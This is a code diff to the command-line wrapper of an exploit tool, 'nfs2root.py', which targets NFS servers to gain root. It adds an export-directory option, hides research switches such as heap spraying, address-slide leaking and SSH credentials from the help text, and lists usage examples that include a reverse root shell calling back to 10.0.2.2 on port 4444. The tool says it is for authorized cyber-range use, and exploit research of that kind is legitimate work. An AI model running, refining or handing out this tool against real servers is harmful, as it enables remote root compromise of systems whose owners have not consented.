@@ -484,10 +484,13 @@ def build_parser():
                      "Remote-only by default; authorized cyberrange use only."),
         epilog="""examples:
   nfs2root.py 10.0.3.50
-  nfs2root.py 10.0.3.50 2049 exploit --payload shell --shell-port 4444
-  nfs2root.py 10.0.3.50 leak --slide 0x3aa00000 --spray 8
-  nfs2root.py 10.0.3.50 trigger --cached 80 --cached 100
-  nfs2root.py 10.0.3.50 exploit --kc --slide-force truth   # INSTRUMENTED
+  nfs2root.py 127.0.0.1 12049 exploit
+  nfs2root.py 10.0.3.50 --export /export/nfs
+  nfs2root.py 127.0.0.1 12049 exploit --payload shell --shell-host 10.0.2.2 --shell-port 4444
+  nfs2root.py 10.0.3.50 leak --slide 0x3aa00000
+
+The callback address is handed to the helper through the NFS export: the
+attacker needs no local file on the server.
 """)
     p.add_argument("host", help="target NFS server")
     p.add_argument("port", nargs="?", default=None,
@@ -522,7 +525,10 @@ def build_parser():
     g.add_argument("--out-dir", default="temp",
                    help="where leak artifacts are written (default: temp)")
 
-    g = p.add_argument_group("exploit (delegated to experiments/tf2_endgame2.py)")
+    g = p.add_argument_group("exploit")
+    g.add_argument("--export", default=None, metavar="DIR",
+                   help="server-side export directory (default /srv/nfs/shared); "
+                        "the helper and the proof/config files live there")
     g.add_argument("--payload", choices=("id", "shell"), default=None,
                    help="id: proof file; shell: reverse root shell (default id)")
     g.add_argument("--cmd", default=None,
@@ -589,6 +595,21 @@ def build_parser():
     p.add_argument("--dry-run", action="store_true",
                    help="print the resolved harness command/env, do not run")
     p.add_argument("--version", action="version", version=f"nfs2root {VERSION}")
+
+    # Keep the help readable: the research/debug knobs stay accepted but are
+    # hidden (they are documented in README/experiments, not in --help).
+    hidden = {
+        "cached", "slots", "nsessions", "datalen", "tag_len", "spray",
+        "triggers", "scan_all", "slide", "init_groups", "out_dir", "cmd",
+        "proof", "retries", "retry_trigger", "no_trigger", "pre", "filler",
+        "warmup", "no_impl_names", "shell_bind", "shell_timeout",
+        "shell_cfg", "boot_id", "jsonl", "rpc_timeout", "kc", "slide_force",
+        "kc_sess", "leak", "quiet", "ssh_user", "ssh_pass", "cleanup",
+        "no_oracle", "dry_run",
+    }
+    for action in p._actions:
+        if action.dest in hidden:
+            action.help = argparse.SUPPRESS
     return p
 
 
@@ -700,6 +721,14 @@ def main(argv=None):
 
     env = dict(os.environ)
     applied = {}
+    export_dir = None
+    if args.export:
+        export_dir = args.export.rstrip("/") or "/"
+        if args.cmd is None:
+            args.cmd = export_dir + "/x"
+        if args.proof is None:
+            args.proof = export_dir + "/p"
+        env["TF_EXPORT_DIR"] = applied["TF_EXPORT_DIR"] = export_dir
     mapping = {
         "TF_PAYLOAD": args.payload,
         "TF_CMD": args.cmd,
